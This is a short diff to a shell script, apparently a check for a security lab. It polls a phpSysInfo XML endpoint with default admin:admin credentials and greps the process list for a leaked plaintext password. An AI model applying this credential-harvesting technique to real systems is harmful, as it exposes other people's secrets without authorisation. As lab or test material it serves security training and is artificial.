@@ -28,7 +28,7 @@ found=0
 for attempt in $(seq 1 15); do
     # phpSysInfo renders the process tree from its XML endpoint; the landing
     # HTML is only the UI shell and does not contain the live process data.
-    curl -fsS -u admin:admin "$base/phpsysinfo/xml.php?plugin=complete" -o /tmp/race-ps-active.xml
+    curl -fsS -u admin:admin "$base/phpsysinfo/xml.php?plugin=PS" -o /tmp/race-ps-active.xml
     if grep -Fq "Wedobackupswithsecur3password5.Noonecanhackus!" /tmp/race-ps-active.xml; then
         found=1
         break
@@ -95,7 +95,7 @@ found=0
 for attempt in $(seq 1 15); do
     # phpSysInfo renders the process tree from its XML endpoint; the landing
     # HTML is only the UI shell and does not contain the live process data.
-    curl -fsS -u admin:admin "$base/phpsysinfo/xml.php?plugin=complete" -o /tmp/race-ps-active.xml
+    curl -fsS -u admin:admin "$base/phpsysinfo/xml.php?plugin=PS" -o /tmp/race-ps-active.xml
     if grep -Fq "Wedobackupswithsecur3password5.Noonecanhackus!" /tmp/race-ps-active.xml; then
         found=1
         break
